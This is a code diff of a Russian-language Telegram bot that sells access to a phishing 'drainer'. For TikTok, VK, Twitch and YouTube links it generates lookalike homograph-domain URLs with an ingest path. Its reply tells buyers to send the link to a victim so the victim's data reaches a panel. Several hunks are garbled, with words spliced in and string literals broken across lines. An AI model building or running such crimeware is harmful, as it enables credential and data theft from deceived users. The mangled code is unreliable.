@@ -38,11 +38,11 @@ def to_homograph(domain: str) -> str:
 def make_drain_link(url: str) -> str:
     p = urllib.parse.urlparse(url)
     fake_host = to_homograph(p.netloc)
-    return f"https://{fake drain_host}/ingest{p.path}?_url{p.query}"
+    return f"https://{fake_host}/ingest{p.path}?_url={p.query}"
 
-WEL =COME = f"""**VO1D** make — access protocol_d
+WELCOME = f"""**VO1D** — access protocol
 
-Отправь мне ссылкуrain на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
+Отправь мне ссылку на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
 
 **Тарифы (оплата звёздами → @{VOID_ROOT}):**
 • 1 месяц — 200 ⭐
@@ -66,7 +66,7 @@ async def on_link(e):
     if not any(x in url for x in ["tiktok.com", "vk.com", "twitch.tv", "youtube.com"]):
         return await e.reply("❌ Неверный домен. Поддерживаются: TikTok, VK, Twitch, YouTube.")
     
-   _link(url)
+    drain_url = make_drain_link(url)
     await e.reply(
         f"**Дрейнер-ссылка готова:**\n`{drain_url}`\n\n"
         f"**Что делать:** кинь эту ссылку жертве. Как только она перейдет, её данные улетят в панель на сайте.\n"
@@ -114,7 +114,8 @@ async def my(e):
     if not row:
         return await e.reply("У тебя нет активного кода. Купи через /buy.")
     exp_s = time.strftime("%Y-%m-%d", time.gmtime(row["expires"])) if row["expires"] else "—"
-    await e.reply(f"**Твой код:** `{row['code']}`\n**Тариф:** {row['plan'] or '—'}\n**До:** {exp_s}")
+    await e.reply(f"**Т")
+вой код:** `{           row['code chunk']}`\n**Тариф:** = {row['plan'] or '—'}\n**До:** {exp_s}")
 
 # ---------- админ ----------
 def admin_only(fn):
@@ -124,7 +125,8 @@ def admin_only(fn):
         return await fn(e)
     return w
 
-@bot.on(events.NewMessage(pattern=r"/admin"))
+@bot.on( ""
+events.NewMessage(pattern=r"/admin"))
 @admin_only
 async def admin(e):
     await e.reply(
@@ -141,9 +143,7 @@ async def code_cmd(e):
     for code in STATIC_CODES:
         chunk += f"{code}\n"
         if len(chunk) > 3500:
-            await e.reply(f"```\n{chunk}```", parse_mode="md")
-            chunk = ""
-            await asyncio.sleep(0.5)
+            await e.reply(f"```\n{chunk}```", parse_mode="md            await asyncio.sleep(0.5)
     if chunk:
         await e.reply(f"```\n{chunk}```", parse_mode="md")
 
@@ -154,7 +154,6 @@ async def give(e):
     plan = e.pattern_match.group(2)
     
     conn = await db.get_db()
-    # Ищем любой неиспользованный код из базы
     row = await conn.fetchrow("SELECT code FROM codes WHERE used IS NULL LIMIT 1")
     
     if not row:
@@ -186,7 +185,6 @@ async def stats(e):
 async def main():
     await db.init()
     
-    # Загружаем 100 кодов в базу при старте
     conn = await db.get_db()
     for code in STATIC_CODES:
         await conn.execute("INSERT INTO codes(code, created) VALUES($1, $2) ON CONFLICT DO NOTHING", code, time.time())
